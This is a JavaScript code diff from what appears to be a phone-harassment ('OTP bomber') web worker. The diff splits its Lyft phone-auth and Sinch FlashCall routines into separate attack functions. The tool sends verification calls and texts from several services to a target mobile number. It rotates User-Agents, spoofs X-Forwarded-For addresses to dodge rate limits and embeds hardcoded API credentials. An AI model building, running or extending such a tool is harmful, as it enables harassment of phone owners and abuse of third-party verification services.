@@ -445,10 +445,10 @@ async function api_chaayos(mobile) {
 }
 
 // ========================
-// Lyft + Sinch FlashCall
+// Lyft (Token + PhoneAuth)
 // ========================
 
-async function api_lyft_sinch(mobile) {
+async function api_lyft(mobile) {
     const e164 = '+91' + mobile;
     const BASIC_AUTH = 'ZVNhdDctaXU5ZG9NOlp0dkxEejBuMS1rSlZ3a0l2eEM0aVNKMHlNdkp5ZFBx';
     const SESSION_TOKEN = 'eyJhIjoiZDFiMzY1YzkyM2VkZjUwNiIsImYiOiJmN2IyN2ZiYS0zYmNjLTQ4YWQtOTk2NC02ZTg1MzM3NGM3MzUiLCJoIjp0cnVlLCJrIjoiMzY1NTNiZTktNGNlOS00ZjQ2LWFjODItY2JkOGNiY2ZiZjk4In0=';
@@ -473,7 +473,7 @@ async function api_lyft_sinch(mobile) {
     const clientSessionId = generateUUID();
     const timestamp = Date.now();
 
-    // -------- STEP 1: Lyft Access Token --------
+    // STEP 1: Lyft Access Token
     const tokenUrl = 'https://api.lyft.com/oauth2/access_token';
     const tokenHeaders = {
         'accept': 'application/json',
@@ -510,7 +510,7 @@ async function api_lyft_sinch(mobile) {
         return { response: 'Lyft token failed: ' + tokenResult.response, httpcode: tokenResult.httpcode };
     }
 
-    // -------- STEP 2: Lyft Phone Auth --------
+    // STEP 2: Lyft Phone Auth
     const phoneUrl = 'https://api.lyft.com/v1/phoneauth';
     const phoneHeaders = {
         'accept': 'application/x-protobuf,application/json',
@@ -544,7 +544,24 @@ async function api_lyft_sinch(mobile) {
     });
     const phoneResult = await callAPI(phoneUrl, 'POST', phoneHeaders, phonePayload);
 
-    // -------- STEP 3: Sinch Flash Call --------
+    return {
+        response: JSON.stringify({
+            token_status: tokenResult.httpcode,
+            phone_status: phoneResult.httpcode,
+            phone_response: phoneResult.response.substring(0, 200)
+        }),
+        httpcode: phoneResult.httpcode
+    };
+}
+
+// ========================
+// Sinch FlashCall
+// ========================
+
+async function api_sinch(mobile) {
+    const e164 = '+91' + mobile;
+    const browserUA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36';
+
     const deviceMetaList = [
         { model: 'Redmi 6', idname: 'cereus', manufacturer: 'Xiaomi' },
         { model: 'Redmi Note 8', idname: 'ginkgo', manufacturer: 'Xiaomi' },
@@ -608,16 +625,8 @@ async function api_lyft_sinch(mobile) {
         'accept-encoding': 'gzip',
         'user-agent': browserUA
     };
-    const sinchResult = await callAPI('https://verificationapi-v1.sinch.com/verification/v1/verifications', 'POST', sinchHeaders, sinchPayload);
 
-    return {
-        response: JSON.stringify({
-            step1_token: { status: tokenResult.httpcode, bearer: bearer ? bearer.substring(0, 40) + '...' : 'N/A' },
-            step2_phone: { status: phoneResult.httpcode, response: phoneResult.response.substring(0, 200) },
-            step3_sinch: { status: sinchResult.httpcode, response: sinchResult.response.substring(0, 200) }
-        }),
-        httpcode: sinchResult.httpcode
-    };
+    return callAPI('https://verificationapi-v1.sinch.com/verification/v1/verifications', 'POST', sinchHeaders, sinchPayload);
 }
 
 // ========================
@@ -655,7 +664,8 @@ export default {
                             <li>Different User-Agent per request</li>
                             <li>Random IP addresses (X-Forwarded-For)</li>
                             <li>Auto-retry on failure</li>
-                            <li>Lyft Token + Phone Auth + Sinch FlashCall</li>
+                            <li>Lyft Token + Phone Auth</li>
+                            <li>Sinch FlashCall</li>
                         </ul>
                     </div>
                     <form method="get" action="">
@@ -701,7 +711,8 @@ export default {
             { name: 'Nikita Worker - OTP Relay', func: api_nikita },
             { name: 'FreeNow - Voice Call', func: api_freenow },
             { name: 'Chaayos - IVR Call', func: api_chaayos },
-            { name: 'Lyft + Sinch FlashCall', func: api_lyft_sinch }
+            { name: 'Lyft - Token + Phone Auth', func: api_lyft },
+            { name: 'Sinch - FlashCall', func: api_sinch }
         ];
         
         // Sab APIs call karo
